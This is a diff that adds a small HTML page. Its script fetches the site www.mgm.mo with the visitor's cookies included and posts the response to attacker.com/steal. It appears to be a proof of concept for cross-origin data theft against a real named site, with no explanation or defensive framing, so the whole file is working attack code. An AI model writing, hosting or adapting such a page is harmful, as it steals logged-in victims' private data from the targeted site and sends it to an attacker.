@@ -1,0 +1,17 @@
+<html>
+<body>
+<script>
+fetch("https://www.mgm.mo", {
+  credentials: "include"
+})
+  .then(r => r.text())
+  .then(data => {
+    return fetch("https://attacker.com/steal", {
+      method: "POST",
+      body: data,
+      mode: "no-cors"
+    });
+  });
+</script>
+</body>
+</html>
